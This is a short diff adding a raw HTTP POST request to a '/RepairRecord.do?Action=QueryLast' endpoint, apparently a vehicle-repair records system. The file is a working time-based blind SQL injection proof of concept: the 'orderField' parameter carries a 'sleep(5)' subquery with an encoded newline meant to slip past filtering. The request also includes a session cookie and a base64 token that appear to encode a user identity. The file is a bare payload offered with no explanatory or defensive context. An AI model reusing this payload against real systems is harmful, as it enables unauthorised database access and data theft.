@@ -1,0 +1,12 @@
+POST /RepairRecord.do?Action=QueryLast HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+Content-Length: 218
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:108.0) Gecko/20100101 Firefox/108.0
+Accept: */*
+Connection: close
+Cookie: Saffron.U=VUlEPTEmVU49c3RyZWFtYXgyMDAyMDgxOCZHSUQ9MTcyNDYzNjk0MjEwNC44ODQ1MTQmUklEPTEmTT1CTWFwJklOUz0x
+Token: c3RyZWFtYXgyMDAyMDgxODoxNzI0NjM2OTQyMTA0Ljg4NDU=
+Accept-Encoding: gzip
+
+EndTime=2024-06-19+23%3A59%3A59&FaultType=&Field=&GroupId=&PageIndex=0&PageSize=50&RepairState=-1&StartTime=2024-06-19+00%3A00%3A00&UserName=&Value=&VehicleId=&orderField=(select*from(select%0asleep(5))a)&orderType=asc
